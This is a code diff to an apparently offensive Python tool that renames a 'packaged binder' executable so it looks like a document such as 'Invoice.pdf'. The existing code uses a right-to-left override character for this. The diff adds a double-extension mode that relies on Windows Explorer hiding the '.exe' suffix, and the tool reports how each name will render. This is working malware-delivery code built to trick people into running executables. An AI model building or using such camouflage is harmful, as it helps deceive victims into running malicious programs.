@@ -20,9 +20,15 @@ import shutil
 RTL_OVERRIDE = "\u202e"
 
 
-def camouflaged_name(display_name: str, real_ext: str) -> str:
+def camouflaged_name(display_name: str, real_ext: str, plain: bool = False) -> str:
     """File whose rendered form is display_name but whose real extension is
     real_ext ('.exe')."""
+    if plain:
+        # Double extension, no RTLO: Explorer hides the known .exe suffix by
+        # default, so "Invoice.pdf.exe" reads as "Invoice.pdf".
+        if display_name.lower().endswith(real_ext):
+            return display_name
+        return display_name + real_ext
     base, _, fake = display_name.rpartition(".")
     if not base:
         raise SystemExit("--name needs a fake extension, e.g. Invoice.pdf")
@@ -39,16 +45,17 @@ def main():
     ap.add_argument("--file", help="packaged binder (.exe)")
     ap.add_argument("--name", required=True, help="display name incl. fake ext, e.g. Invoice.pdf")
     ap.add_argument("--move", action="store_true", help="rename instead of copy")
+    ap.add_argument("--plain", action="store_true", help="double extension, no RTLO")
     ap.add_argument("--render-only", action="store_true", help="print the rendered name and exit")
     ap.add_argument("--print-name", action="store_true",
                     help="print the physical (RTLO) name and exit")
     args = ap.parse_args()
 
     if args.render_only:
-        print(rendered_form(camouflaged_name(args.name.strip(), ".exe")))
+        print(rendered_form(camouflaged_name(args.name.strip(), ".exe", args.plain)))
         return
     if args.print_name:
-        print(camouflaged_name(args.name.strip(), ".exe"))
+        print(camouflaged_name(args.name.strip(), ".exe", args.plain))
         return
 
     if not args.file:
@@ -58,7 +65,7 @@ def main():
     if ext != ".exe":
         raise SystemExit("source must end in .exe to execute on double-click")
 
-    dst = os.path.join(os.path.dirname(src), camouflaged_name(args.name.strip(), ".exe"))
+    dst = os.path.join(os.path.dirname(src), camouflaged_name(args.name.strip(), ".exe", args.plain))
     (shutil.move if args.move else shutil.copy2)(src, dst)
     print(f"[+] wrote {dst}")
     print(f"    renders in Explorer as: {rendered_form(os.path.basename(dst))}")
